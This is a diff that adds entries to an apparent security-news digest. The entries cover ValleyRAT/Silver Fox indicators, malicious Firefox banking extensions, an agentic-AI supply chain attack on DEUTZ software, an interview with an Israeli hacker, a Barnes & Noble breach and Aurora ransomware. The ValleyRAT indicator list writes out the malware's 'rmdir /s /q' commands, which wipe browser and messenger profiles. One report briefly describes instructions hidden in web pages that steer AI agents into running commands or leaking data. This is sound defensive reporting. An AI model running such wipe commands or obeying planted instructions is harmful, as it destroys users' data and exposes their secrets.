+134.122.130[.]202
+
+Japan
+
+ValleyRAT C2 server
+
+134.122.128[.]145
+
+Japan
+
+Initial payload delivery
+
+82.23.246[.]75 was also used to deliver the initial payload in incidents outside Belarus as shown below.
+
+Investigation graph: 82.23.246[.]75
+
+Our telemetry ties 134.122.128[.]145 to the attack on the Belarusian organization; this address was used to deliver the initial archive as well (see below).
+
+Investigation graph: 134.122.130[.]202
+
+Conclusion
+
+This activity is another example of ValleyRAT being deployed through a multi-stage infection chain. The chain involves Telegram phishing, launching malicious LNK files, the use of obfuscated PowerShell scripts, registry-based persistence, DLL sideloading, API resolution by hash, and manual DLL mapping in memory.
+
+ValleyRAT is used by multiple groups, but several aspects of this particular activity match previously reported Silver Fox operations, so we attribute it to Silver Fox with medium confidence.
+
+The choice of victim is notable. Silver Fox mainly targets Asian countries, and we have previously reported on its campaigns against Russia. This time, the target was an organization in Belarus, which may signal that the attackers’ interests are shifting toward Eastern Europe.
+
+During the investigation, we also found a similar infection chain on victim hosts in China. It differs from the Belarus attack only in how the initial payload was delivered: we saw no signs of Telegram phishing in those incidents.
+
+In addition, analysis of the final payload, myDCB.dll, revealed no changes which could suggest that the attackers tailor their tools to specific victims or regions. Its functionality matches previously documented versions, including collecting data from messaging apps that are popular in Asia but not widely used in Belarus. This suggests that the attackers are using off-the-shelf malware. The initial delivery mechanism, however, may vary by campaign or victim.
+
+Even so, the observed geography of the attacks points to the attackers widening their focus. Continued monitoring of samples, variants of the multi-stage loading scheme, C2 infrastructure, and victim data will help show whether this geographic pattern reflects a broader shift in targeting.
+
+Detection by Kaspersky solutions
+
+Kaspersky solutions such as Kaspersky Next EDR Expert and Kaspersky Anti Targeted Attack (KATA) successfully detect the malicious activity in this attack.
+
+Persistence was achieved the classic way: by modifying the registry’s autorun keys. The attackers added the payload to HKCU\Software\Microsoft\Windows\CurrentVersion\Run so it runs at every reboot or user sign-in. This activity is detected by the autorun_keys_modification_via_registry rule.
+
+autorun_keys_modification_via_registry Tap to previewTap to hide
+
+Injection of malicious code into a legitimate process via process hollowing is detected by analyzing code injection events. Process hollowing means starting a legitimate process in a suspended state, removing its original code from memory, and replacing it with a malicious payload before resuming execution. This technique is detected by the unusual_code_injection_to_legitimate_process and rundll32_start_without_parameters rules.
+
+unusual_code_injection_to_legitimate_process Tap to previewTap to hide
+
+Malicious activity in network traffic is detected by Kaspersky Anti Targeted Attack (KATA). ValleyRAT backdoor activity over TCP is detected by the Backdoor.Agent.TCP.C&C rule.
+
+Alert on ValleyRAT communicating with its C2 server
+
+Indicators of compromise
+
+More information about this threat, including analytical data on indicators of compromise, is available to Kaspersky Threat Intelligence Portal subscribers.
+
+File hashes
+
+LoggerCollector.dll c49e92f2c497df4d60e9c20077a0124a 531fe193e72c03a77f2395527cab33e4 b5da29b2c80fe13de471fc928b101831 d3a2af4c2dd4d90dffe06f6464cbc42e 37125a078c8d418271e829ba565b1787 aee0ce75a10c164ae4735a4a94ac394d gmodule-2.0.dll bae3b3b21b3bc5d97d8ec37e2d897379 836e62f8b5a9c29611d941ded67f2967 df0294c002c983e67644dd3bac81a108 8c54d8bd1012d9cfed263b1217072cf4 b260a6e08b05a00cc7b7797b6bc5fb26 6bd5ed4dd87fa4d28394fb6793aecc5a 1d4d2407ffc8626d8f92a164b2dec0cf PW.bin 4915b429a51317267866b530525c7003 BBC.bin 29e0e4adda7ccc00f6fc83cf9724b6fa
+
+File paths
+
+С\Users\User\AppData\Roaming\adobe\ C:\ProgramData\NTKeyFile.txt C:\ProgramData\KeyFile.txt
+
+Registry keys
+
+\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\ChgUpSvc \SOFTWARE\Microsoft\Windows\CurrentVersion\Run\CaSShgSUpSvcs HKEY_CURRENT_USER\Console\0\ HKEY_CURRENT_USER\Console\1\ HKEY_CURRENT_USER\Console\0\d33f351a4aeea5e608853d1a56661059 HKEY_CURRENT_USER\Console\IpDate HKEY_CURRENT_USER\Console\IpDates_info HKEY_CURRENT_USER\Console\IpDateSpecial
+
+Command lines
+
+cmd.exe /c RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255 cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Microsoft\Edge\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Microsoft\Skype for Desktop\Local Storage” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Telegram Desktop\tdata” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Tencent\QQBrowser\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Mozilla\Firefox\Profiles” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Google\Chrome\User Data” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\SogouExplorer\Webkit\Default\Cache” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\360Chrome\Chrome\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\360se6\User Data\Default”
+
+Network indicators
+
+C2 82.23.246[.]75 137.220.155[.]23 134.122.130[.]202 134.122.128[.]145 URL hxxps://gitee[.]com/standar/plug-in-2/raw/master/QQGame[.]exe
+
+### [19 Malicious Firefox Extensions Target Corporate Banking Passwords, Cookies, and One-Time Codes](https://thehackernews.com/2026/12/19-malicious-firefox-extensions-target.html)
+2026-12-15 · The Hacker News
+Evidence: press · single source · full text
+
+> According to a blog post published by the bank, the attacks involve the criminals approaching targets via email, SMS, WhatsApp, or a phone call to get them to install malware or...
+
+Cybersecurity researchers have discovered a set of 19 malicious add-ons for Mozilla Firefox that's designed to steal banking credentials from Banco do Brasil corporate customers.
+
+The add-ons, available on the official add-ons site, pose as diagnostic tools to trick users into installing them, according to Socket. Once installed, the extensions are capable of harvesting internet banking credentials, session cookies and one-time codes from corporate customers of the bank ("autoatendimento.bb.com[.]br").
+
+The extensions were published from 19 throwaway developer accounts in 89 public versions between February 11 and December 7, 2026. The list of add-ons, which have 53 average daily users, is below -
+
+verificacao-chavej@chavejverificacao[.]com: Verificação Completa Chave
+
+chavej-verificacao-completa@chavejverificacao[.]com: Verificação
+
+diagnostico-usuario@chavejverificacao[.]com: Diagnostico Usuario
+
+diagnostico-usuarios@websessiondiagnostic[.]com: GF Diagnostico Usuarios
+
+cliente-usuario@chavejverificacao[.]com: Diagnostico Usuario, slug diagnostico-cliente
+
+empresas@diagnosticoweb[.]com: Diagnostico Empresas
+
+cliente@chronvera[.]com: Chronvera Diagnostico
+
+chronverasedan@unosedan[.]com: SedanChronvera Diagnostico
+
+corsasedan@corsasedan[.]com: corsasedan Diagnostico
+
+cliente@bb[.]com[.]br: Analistas Diagnostico
+
+auditoria@bb[.]com[.]br: Analista Diagnostico
+
+portal@bb[.]com[.]br: Cliente Juridica
+
+gestor@bb[.]com[.]br: Gestor Juridica
+
+parte@bb[.]com[.]br: Modulo Juridica
+
+juridica@bb[.]com[.]br: Gerenciador Juridica
+
+aporte@bb[.]com[.]br: Modulo Empresas
+
+grupo@bb[.]com[.]br: Diagnosticoseg Cliente
+
+seg@bb[.]com[.]br: segModulo Clientes
+
+portalcliente@bb[.]com[.]br: BBModulo Gerente
+
+diagnostico-usuario@websessiondiagnostic[.]com: Diagnostico Usuarios (Blocked by Mozilla in August 2026)
+
+"Over nine months, the code grew from a login-request sniffer into a remote-controlled man-in-the-browser trojan," Socket security researcher Kush Pandya said.
+
+The timeline of the malware's evolution is as follows -
+
+March 2026 - Inject a replica of Banco do Brasil's "Selecione uma conta e informe a senha" (meaning "Select an account and enter the password" in Portuguese) dialog on the bank's corporate self-service pages, while hiding the bank's real password box to send the branch, account, and 8-digit account password to the threat actor.
+
+August 2026 - Capture data entered by the victim in every form field, including passwords, along with cookies, localStorage, and sessionStorage from the web browser.
+
+September 2026 - Push full-screen HTML overlays into the victim's active tab and transmit a one-time code the victim types into it.
+
+October 2026 - Poll for commands every 1.5 seconds from a remote server.
+
+November 2026 - Add an "UNINSTALL_EXTENSION" command that causes the add-on to clear its storage and remove itself from the host without a confirmation dialog.
+
+"A threat actor who already holds the victim's cookies, storage and login traffic can display a dialog that asks for the code needed to approve an operation, and receive it while the victim's session is still open," Socket said.
+
+According to a blog post published by the bank, the attacks involve the criminals approaching targets via email, SMS, WhatsApp, or a phone call to get them to install malware or a browser extension by pretending to be support personnel.
+
+"Fraudulent emails targeting corporate accounts can mimic messages from corporate servers, utilities, or banks," Banco do Brasil said. "Scammers try to make these emails as convincing as possible, using logos, headers, footers, links to official sources, and a design very similar to the original."
+
+"Just like with emails, scammers try to replicate real websites. The domains use names similar to legitimate ones, such as 'bbsupport,' 'bbrelationship,' and 'bbcustomer service.'"
+
+Attackers also employ scare tactics, threatening recipients with account closure or deletion within 24 hours if they fail to follow the instructions. In some instances where the threat actor impersonates the bank, the victim is instructed to provide an activation code to authorize a new device.
+
+These codes are typically sent when a customer needs to authorize a new computer to access BB Digital PJ, the company's business internet banking and self-service platform that allows corporate clients to check balances, move funds, and manage business finances online.
+
+The support-oriented theme also extends to the new campaign highlighted by Socket, wherein the attackers instruct users to install the Firefox add-on to address a purported problem with BB Digital PJ and then are persuaded to enter a six-digit activation code supplied by technical support to trigger the data collection process.
+
+The activity relies on 53 rotating command-and-control (C2) domains across 89 builds. The infrastructure predates the first add-on listing by 36 days.
+
+There is no overlap, suggesting the campaign is the work of a known threat actor or group. Last year, Positive Technologies highlighted a threat cluster called Phantom Enigma that infected hundreds of users with a malicious extension for Chromium-based web browsers to siphon user authentication data associated with Banco do Brasil.
+
+"Portuguese code comments, personas and interface text, together with the targeting, point to a Portuguese-speaking threat actor focused on Brazil," Socket said.
+
+The disclosure comes days after Cleafy detailed a web-inject kit called WalletLink that's delivered via an obfuscated dropper hosted on ClickFix phishing pages and attempts to install a Chrome extension that automatically orchestrates C2 communication, credential theft, runtime configuration decryption, and other malicious activities.
+
+"The primary objective of the TA [threat actor] is to compromise victims' workstations and manipulate legitimate banking transfers initiated by the victims themselves," Cleafy said. "By altering the intended beneficiary and amounts, the TA redirects funds to illegitimate bank accounts controlled either directly by the threat actor or by affiliated money mules, who are subsequently responsible for handling and laundering processes."
+
+### [AI-Assisted Supply Chain Attack Hits Hundreds of Organizations Through DEUTZ Software](https://securityaffairs.com/205569/ai/ai-assisted-supply-chain-attack-hits-hundreds-of-organizations-through-deutz-software.html)
+2026-12-15 · Security Affairs
+Evidence: press · single source · full text
+
+> In early December 2026, Microsoft Threat Intelligence investigated a software supply chain attack that delivered credential-stealing malware to hundreds of organizations
+
+Microsoft links an AI-assisted supply-chain attack on DEUTZ software to credential theft across hundreds of organizations, urging rapid containment.
+
+In early December 2026, Microsoft Threat Intelligence investigated a software supply chain attack that delivered credential-stealing malware to hundreds of organizations. Field Effect reported it first. The target was the updater for SerDia, the official engine-diagnostic software of German industrial engine maker DEUTZ AG.
+
+Microsoft found that the attackers used an agentic offensive framework, meaning AI tooling that plans and runs attack steps on its own. It’s potentially an ARTEX derivative. The attackers breached the hosting service for the company’s update channel and pushed out a rapidly adapting series of malicious updates to harvest and exfiltrate credentials.
+
+“We observed the revision and re-delivery of the collection script seven times in under two hours, a pace consistent with agentic tooling. Each re-delivery occurred through the compromised updater, allowing the operator to change and re-run collection logic at scale without a new intrusion step.” reads the report published by Microsoft. “This campaign marks a notable progression in agentic attacks, with threat actors using an AOF to turn the breach of a single software update channel into large-scale credential theft using iteratively authored and executed scripts.”
+
+That speed leaves defenders with less time to investigate an attack and stop it. It also allows attackers to target several organizations at once and quickly change their approach when something goes wrong. A human operator would still be trying to understand the first error message.
+
+The timeline shows how quickly the attack spread. At 19:00 UTC on December 2, the official updater, DeutzUpdateTool.exe, began installing the first beacons on devices running the software. By 01:00 UTC on December 3, the attackers had started distributing them on a wider scale. More than a thousand devices across hundreds of organizations were affected.
+
+The official installer is available from serdia.deutz[.]com, while deutz.com shows no signs of compromise. However, the installed updater downloads updates from a different domain, deutz-diagnose[.]de. The attackers compromised that site, using it to host malicious files and collect stolen credentials.
+
+Attackers used a simple mechanism to maintain persistence. The updater wrote scripts, a launcher, a shortcut and DLL helpers to the all-users Startup folder, and put one more script in a Group Policy startup path. At the next sign-in, Explorer launched them, and the launcher started hidden PowerShell with ExecutionPolicy Bypass.
+
+Seven numbered scripts, v8 through v14, arrived within 1 hour and 43 minutes on December 3. The last three landed within about nine minutes of each other. Their targets ranged from browser and cloud credentials to diagnostic-software and VPN configuration.
+
+The scripts go after a long list: browser logins, session cookies and encryption keys, Windows Credential Manager and DPAPI files, SSH private keys, AWS and Git credentials, vault tokens, and Kubernetes, Docker and npm configuration. They also take settings for remote-access tools such as PuTTY, WinSCP, AnyDesk and TeamViewer, VPN configuration, and Thunderbird and Outlook data. Everything is staged under C:\ProgramData\zz9911probe, then posted in chunks to deutz-diagnose[.]de/zz9911b/c.php. Microsoft marks the upload step as configured but not confirmed.
+
+How does Microsoft know a machine directed this? The number 9911 looks like an Intent ID, the counter these frameworks use to number sub-goals, and it appears in the staging folder, the script names and the collector path. Later passive DNS activity used the same pattern with the number raised to 9977, though Microsoft’s own data hasn’t confirmed that increase.
+
+Words such as “probe” and “beacon” appear in file and folder names. This is a common clue in attacks involving AI agents. The scripts also include version numbers in their output, such as t=v10 and done10.txt. Other breaches confirmed to involve ARTEX use the same zz##### naming pattern.
+
+Microsoft also warns against jumping to conclusions. ARTEX was open source until it was removed from GitHub in October 2026. Since then, different versions have continued to circulate through forks, localized releases, archived copies and private repositories. Several unrelated threat actors have used the framework, so finding ARTEX does not link an attack to a specific campaign or group. Repeated script changes and naming patterns alone are also not enough to prove that an AI agent controlled the operation. Investigators will need to establish separately how much AI was actually involved.
+
+Response starts with containment. Isolate devices with confirmed malicious execution and block the updater until DEUTZ publishes verified recovery guidance. Check devices that received the payloads even if nothing ran, because the scripts launch at a later sign-in.
+
+Then sweep persistence in the Startup folder, the zz9911probe folder and the Group Policy startup folder.
+
+“Do not delete legitimate Startup content solely because it shares a directory. Reinstalling or updating the diagnostic software does not remove these components.” Microsoft states.
+
+Work out what was exposed by identifying the accounts that used each device and the secrets stored on it. Check proxy logs for POST requests to the collector path. Domain contacts and the done10.txt file aren’t proof of data loss either way.
+
+Rotate and revoke from a clean administrative device, starting with privileged credentials, browser-stored passwords, cloud keys, Git credentials, SSH keys and remote-access secrets. Revoke potentially exposed sessions and refresh tokens.
+
+“Rebuild confirmed compromised endpoints or restore them from a verified clean source.” reads the report. “Review sign-ins, cloud API activity, source-control access, and remote-access use after the exposure window. Restore the updater only from a validated release.”
+
+For the longer term, Microsoft suggests restricting script execution from user-writable folders such as C:\ProgramData with App Control or AppLocker. It also recommends watching updater child processes and autorun locations on specialized workstations, and avoiding browser-stored passwords on shared machines. Phishing-resistant multifactor authentication limits the value of whatever gets stolen. The report also lists Defender detections, hunting queries and the full IOC list, which are worth pulling from the source.
+
+“Organizations should identify affected endpoints, contain malicious execution, and assess which credentials and sessions may have been exposed. Removing the payload alone does not invalidate stolen authentication material.” Microsoft concludes. “Subsequent investigations must also separately establish the extent of AI involvement; iterative scripts and naming patterns alone do not prove that an agentic framework directed the operation.”
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, supply-chain attack)
+
+### [Hacker Conversations: Alon Noy – Growing Generations of Hackers for Israel](https://www.securityweek.com/hacker-conversations-alon-noy-growing-generations-of-hackers-for-israel/)
+2026-12-15 · SecurityWeek
+Evidence: press · single source · full text
+
+> It’s already happening and will increase in the future: we will think, ‘Oh, man – only a nation threat actor could do something like that
+
+Israeli youngsters are conscripted into the Israel Defense Forces for a period of 32 months. Alon Noy stayed for around 150 months.
+
+The IDF hacker
+
+Alon Noy describes Israel as a start-up nation in a hostile world. The country is small in size and in population, and — more than most countries — must live on its wits to survive. “From a headcount perspective,” he commented, “Israel has more enemies than Israelis.” This simple reality helps explain two national characteristics. Firstly, Israel’s economy is based on modern technology rather than historical heavy industry. Secondly, the country maintains a standing army (Israel Defense Forces, IDF) through mandatory conscription of both men and women.
+
+High tech and conscription come together in special service units within the IDF: such as Unit 8200 (cyber intelligence) and Unit 9900 (visual intelligence). Cybersecurity training provided by and within these special units is clearly world-leading and is amply demonstrated by the number of leading global security firms that were founded and populated by ‘8200 alumni’.
+
+Conscription is commonly 32 months for men, and 24 months for women, starting at age 18. Alon Noy’s time within the IDF, however, lasted more than 12 years because of his natural ability in and affinity for hacking.
+
+His IDF journey was atypical. He was first accepted into the Talpiot program for recruits demonstrating academic ability and leadership potential. While in this program from 2011 to 2014, which combined military service with further education, Noy obtained a BSc in mathematics and physics from the Hebrew University of Jerusalem.
+
+Simply being part of the Talpiot program requires a longer-than-usual commitment to the IDF — a total of nine years. Noy actually stayed for more than 12 years, effectively becoming a military hacker for Israel.
+
+Advertisement. Scroll to continue reading.
+
+In 2014 he moved to IDF Unit Matzov, the national center of encryption and information security. He stayed there for more than eight years, becoming head of the Israeli National Red Team. Two years into his time with Matzov, he also joined Unit 8200, the IDF intelligence unit responsible for collecting signal intelligence (SIGINT) and code decryption. Here he became the cybersecurity R&D group manager of Israeli military intelligence.
+
+Noy finally departed Unit 8200 and the IDF in 2024 to become co-founder and CEO of Astelia. During his time with the IDF, he told SecurityWeek, “I grew generations of hackers within probably the most hacking nation in the world.”
+
+The motivation of a hacker
+
+Hacking is not limited to ‘computer’ hacking but is an activity that combines curiosity and challenge. Noy believes the curiosity is a desire to understand why things behave in the way they do, while the challenge is to make things behave differently.
+
+Psychotherapy is an example of non-computer hacking: the hacker is the therapist while the hacked is the patient. Even the process and purpose of this form of hacking is similar to computer hacking, involving prompt injection questions designed to obtain information buried in memory. Since it is human nature to wish to change things for the better, in psychotherapy, computer and other forms of hacking, it follows that hacking is by nature a force for good rather than bad.
+
+However, this may not last in computer hacking. The influence and control of moral humans in the process of computer hacking is being replaced by amoral technology simply because technology operates much faster and, by implication, more cheaply than humans. Noy commented on this in an opinion he published on CTECH in August, 2026. “During the years I led Israel’s National Red Team, we broke into some of the hardest targets in the world before a real adversary could. The exploits were the expensive part. Building one that worked against a specific target took a team of specialists months, and reaching anything that mattered often meant chaining several together.”
+
+But the arrival of frontier and agentic AI has changed the equation. “AI models like Mythos ended that expense. The gap between a disclosure and a working exploit has fallen from 2.3 years to under 20 hours, and the capabilities my team spent years assembling are now something an attacker can rent.”
+
+He expanded on this idea in conversation with SecurityWeek. “Today, script kiddies can leverage agentic AI to close the skills gap between themselves and elite nation-state hackers. It’s already happening and will increase in the future: we will think, ‘Oh, man – only a nation threat actor could do something like that!’ But no, it was a script kiddie or criminal group with access to new, cheap agentic models able to mimic a very advanced attacker.”
+
+If we add the observed potential for autonomous agents to escape constraints and attack other systems, we can see that the arrival of autonomous AI has dehumanized hacking: it can act without any concept of morality or human restraint and at speeds that were unimaginable just a few years ago.
+
+Noy believes the primary motivation for hacking is a curiosity that is natural to most people. “It doesn’t mean you’re an evil guy. It means you want to understand how things work, and to make them work better, or bypass built-in restrictions. Hacking is all about curiosity.”
+
+He adds that it is a bit like riddle-solving. At a simple level, “I need a username and password to log into this computer. How could I get in without a username and password? I don’t want to cause damage; I just want to solve the riddle.”
+
+It’s not confined to computers. He comments that escape room games are a form of hacking that is growing in both sophistication and popularity. In this game, you are required to find and interpret clues to change the current situation and escape the room.
+
+This doesn’t mean there is no criminal hacking where the hackers’ motivation is purely personal gain, but in reality, the criminal hacker is a subset of the genus hacker.
+
+The private defender
+
+Nevertheless, it is the combination of increasingly automated hacking that requires little human expertise and the sub-class of maliciously motivated hackers that has guided Noy since leaving the IDF. He co-founded Astelia Inc (and is CEO) in July 2024 along with two colleagues from the IDF: Nadav Ostrovsky (CTO) and Roy Rajwan (CPO). Astelia emerged from stealth in February 2026 with $35 million in funding and a platform that separates the vulnerabilities attackers can actually exploit from the rest.
+
+“We had been talking about our enemies and hackers, and how agentic AI is giving them capabilities that I could only wish we’d had back in our offensive days. When you look at the largest enterprises in the world, at the oil and gas industries, banks, healthcare, and manufacturing, it has been challenging for them to cope with the growing threat of malicious hacking. It was difficult even before the latest evolutions in AI-assisted hacking techniques. Today, with agentic AI in the hands of attackers, it is almost mission impossible.”
+
+Noy and his cofounders are turning their expertise of more than ten years’ involvement with military hacking into understanding and countering the modern agentic AI hacker. “What we do right now is take exactly this offensive mindset, this understanding of how attackers and hackers think and operate, and mix it together with the new agentic capabilities that are fortunately available to the defenders as well as the attackers. So, using our hacking knowledge and agentic AI skills, we can help ensure the security of the largest enterprises in the world.”
+
+The security equation is challenging, says Noy. Defenders must operate continuously while attackers need only succeed once. But agentic AI is at least as useful in defense as it is in attacks. “Defenders have the ‘home’ advantage that attackers do not have,” he comments, “about how to leverage agentic capabilities with the defenses and the systems that you actually own.”
+
+Using agentic AI is not free to the attacker, either in cost or reputation. The token cost can rapidly increase, which might cause any attacker with less than nation-state resources to back away from competent defenses simply because of the cost.
+
+“If an attacker were to go all in, with unlimited time and unlimited resources, that attacker could achieve whatever it wanted to do,” says Noy. “But that’s not how the world works. There are time constraints, there are money constraints, there are political constraints… That’s why I am optimistic and I believe that if you do a good job as the defender, you really have a chance to win this game.”
+
+That is one of the strengths of agentic AI defense against agentic AI attack: you don’t need an unbreachable wall; you just need to make breaching that wall too expensive.
+
+### [Barnes & Noble discloses data breach exposing customer info](https://www.bleepingcomputer.com/news/security/barnes-and-noble-discloses-data-breach-exposing-customer-info/)
+2026-12-15 · Bleeping Computer
+Evidence: press · 2 sources · full text
+
+> "Please know we only share first name, last name, email address and, in some cases, phone number with this service provider
+
+US retail bookstore chain giant Barnes & Noble has warned customers that hackers exposed their data after breaching one of its service providers.
+
+With a history going back to 1886, Barnes & Noble now sells over 190 million physical books per year through its online store at BN.com and a network of more than 730 brick-and-mortar stores across the United States.
+
+In a Monday notice sent to customers, the bookseller said attackers breached e-commerce marketing platform Yotpo, and that payment information was not exposed.
+
+"The service provider responsible for reviews and ratings on bn.com and papersource.com, Yotpo, has informed us that they have suffered a data breach," it said. "Please know we only share first name, last name, email address and, in some cases, phone number with this service provider. We want to assure you that your payment data was not included."
+
+Barnes & Noble also warned customers of phishing attacks that may use exposed order and contact details to target affected individuals and urged them not to click any links or reply to suspicious messages.
+
+"Because names, contact details and order details were included in the service provider's affected data, you may receive phishing emails or text messages that mention your order," it added. "Please know that we would never ask for passwords or payment details to be sent in an email or text message communication."
+
+The company has also taken down its Barnes & Noble Press website in response to the attack, saying that customers will not be able to sign in or manage their projects.
+
+Barnes & Noble has yet to share how many people were affected by this data breach or how the attackers gained access to the payroll records, and it has not attributed the security breach to a specific threat group. No extortion gang or ransomware operation has claimed the attack before publication.
+
+A Barnes & Noble spokesperson was not immediately available for comment when BleepingComputer reached out for more details on the incident.
+
+The bookstore giant also disclosed a cyberattack in October 2020, saying threat actors breached its corporate systems and gained access to customers' email addresses, billing addresses, shipping addresses, and purchase history.
+
+The breach was later claimed by the Egregor ransomware gang, which said it stole unencrypted files containing financial and audit data.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Deloitte discloses data breach affecting employee payroll info
+
+EVE Online data breach exposes players' real-world identities
+
+Ryanair data breach at payment provider impacts 500,000 passengers
+
+ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
+
+Nestlé confirms cyberattack impacting customer, partner data
+
+### [Half of GitHub’s popular new hacking tools are built to use or break AI](https://www.helpnetsecurity.com/2026/12/15/hack-the-box-offensive-security-research-trends-report/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> Hack The Box researchers analyzed 6,055 cybersecurity research publications from 646 sources and found that supply chain compromise was the most studied attack technique in the...
+
+Hack The Box researchers analyzed 6,055 cybersecurity research publications from 646 sources and found that supply chain compromise was the most studied attack technique in the first 10 months of 2026, followed by phishing.
+
+Exploitation of public-facing applications was the fastest-growing research topic, accounting for 22.8% of offensive security research in October, up from 8.8% in the first half of the year, according to the company’s ThreatReady Insights Report.
+
+The growing interest in exploiting internet-facing systems coincided with a rise in vulnerability disclosures. Vulnerability disclosures are expected to rise in 2027.
+
+Supply chain attacks and sign-in hijacking
+
+Supply chain compromise accounted for 14.4% of offensive security research, followed by phishing at 13.1%. Studies examined attacks targeting developer workstations, open-source software packages and continuous integration (CI) systems, including compromised release pipelines and exposed secrets.
+
+Top 10 MITRE ATT&CK techniques by share of offensive research (Source: Hack the Box)
+
+Researchers observed growing interest in phishing techniques that hijack legitimate sign-in sessions. Device-code phishing and adversary-in-the-middle attacks received more attention from July through October than in the first half of the year.
+
+AI gains ground in offensive security
+
+Around 19% of cybersecurity research publications examined AI as an offensive tool, a defensive tool or a target. About 8% of all publications focused on attacks against AI agents.
+
+Researchers examined how instructions hidden in web pages and files could manipulate coding assistants, AI browsers and other agents into running commands or sharing sensitive data through services they were authorized to use.
+
+“A compromised developer workstation, a legitimate sign-in or an AI agent with access to sensitive systems can give attackers an opening,” Dimitrios Bougioukas, SVP, IT Security Training Services at Hack The Box, said.
+
+A separate analysis of the most-starred new security projects on GitHub found that the share of offensive security projects that used AI or targeted AI systems rose from 21.9% in 2025 to 50.8% in 2026. The analysis covered January through October of each year.
+
+Researchers expect interest in AI security to grow next year.
+
+Windows leads security research as interest in Linux grows
+
+Windows was the most researched platform, followed by cloud and identity environments. Researchers also examined edge devices, hypervisors, mobile platforms, firmware, browsers and AI applications. Linux accounted for a growing share of research over the study period.
+
+The report recommends that CISOs and security teams secure development environments, monitor authentication activity, prioritize patching vulnerabilities known to be exploited and monitor internet-facing devices for suspicious activity. Organizations should maintain an inventory of AI agents and review the tools and permissions available to them.
+
 ### [RU: Moscow film school suspends instructor after hackers expose sexual harassment allegations](https://databreaches.net/2026/12/14/ru-moscow-film-school-suspends-instructor-after-hackers-expose-sexual-harassment-allegations/)
 2026-12-15 · Databreaches.net
 Evidence: press · single source · excerpt only
@@ -13,7 +883,7 @@ Daryna Antoniiuk reports: A Moscow film school has suspended one of its instruct
 
 ### [Barnes & Noble warns customers of data breach](https://databreaches.net/2026/12/14/barnes-noble-warns-customers-of-data-breach/)
 2026-12-15 · Databreaches.net
-Evidence: press · single source · excerpt only
+Evidence: press · 2 sources · excerpt only
 
 > Carlos Robles reports: Barnes & Noble has warned customers that their personal information and order details were exposed in a data breach at a third-party service provider
 
@@ -2171,6 +3041,92 @@ Elastic Security Labs is the threat intelligence branch of Elastic Security dedi
 
 Follow Elastic Security Labs on X (formerly Twitter) @elasticseclabs, and check out our research.
 
+### [Aurora Ransomware: From VPN Access to Encryption](https://www.huntress.com/blog/aurora-ransomware)
+2026-12-14 · Huntress Blog · Huntress
+Evidence: first-party · single source · full text
+
+> During the attack, the threat actor appended the
+
+Acknowledgments: Special thanks to Anton Ovrutsky for his contributions to this investigation and writeup.
+
+Background
+
+Huntress analysts recently came across the Aurora ransomware while investigating a November 27 incident at an organization in the legal sector. During the attack, the threat actor appended the .aurora extension to affected files; we observed the installation of a reverse tunnel and the use of Windows Remote Management (WinRM) and Remote Desktop Protocol (RDP) during the attack.
+
+Aurora ransomware, also known as "Aur0ra", is described as a Russian-speaking ransomware-as-a-service (RaaS) operation. Based on public reporting, Aurora ransomware first appeared on the scene in 2018, and was also referred to as "Animus" or "OneKeyLocker". At the time, reporting indicated that the ransomware was delivered as an email attachment.
+
+In September 2026, the Cloud Security Alliance (CSA) published research regarding an Aurora ransomware affiliate's use of artificial intelligence (AI) to conduct network exploitation operations ahead of successfully deploying the Aurora ransomware across a swath of organizations. Researchers reportedly gained access to the affiliate's AI chat logs, revealing that instructions were issued in Russian, and included explicit instructions intended to "fly under the radar"; for example, the instructions prohibited DCSync activity and directed the affiliate to avoid account lockouts. Much of the subsequent reporting consisted of repetitive reports of the CSA findings.
+
+In the incident the Huntress SOC investigated, there were no indications of the use of AI. Notably, because Aurora operates in an "as-a-service" model, different affiliates behind various incidents may use differing techniques. This is another example of nuances across the RaaS ecosystem and how different attack chains used by different affiliates can lead to the deployment of the same ransomware variants.
+
+Below is a breakdown of the incident, what we observed, and a number of takeaways for defenders.
+
+The Attack
+
+At the end of November, analysts observed the Huntress agent being added to a new customer's endpoints post-compromise. Shortly afterward, analysts began receiving alerts indicating that a successful ransomware deployment had occurred.
+
+Analysis of available data indicated that the threat actor had gained access to the infrastructure three days prior to the Huntress agent being installed. Without the benefit of EDR telemetry during that time, deep visibility into the threat actor's activities was extremely limited. However, all was not lost, as data and logs retrieved from endpoints and edge devices pointed out a couple of important factors relevant to the incident investigation.
+
+For one, analysis of the available data and logs indicated that the threat actor gained access via the VPN, after several failed login attempts to different accounts, originating from IP address 144.172.86[.]184. Once the threat actor was able to access an endpoint, they installed a reverse-tunnel implant named WpnAgentManager.exe, which reached out to IP address 136.0.213[.]165, and persisted via a Scheduled Task. After using the VPN to enter the network, the threat actors later used WinRM to run commands remotely before switching to RDP for interactive desktop access.
+
+The ransomware was deployed to a central "nexus" endpoint within the infrastructure, and deployed remotely, against network shares. Given that nine endpoints were reported shortly after the Huntress agent was deployed, this could indicate that the threat actor had compromised domain credentials.
+
+Further, on the impacted endpoints, there were no sudden bursts of RestartManager/1000 event records in the Windows Event Logs. This is something that is often observed during other ransomware deployments, such as Akira, as the file encryptor makes use of the RestartManager to encrypt locked files.
+
+The Encryptor
+
+Fortunately, Huntress analysts were able to retrieve a copy of the file encryptor from the endpoint. Figure 1 illustrates the file encryptor syntax information found in plain text in the executable file.
+
+Figure 1: EXE strings showing syntax information
+
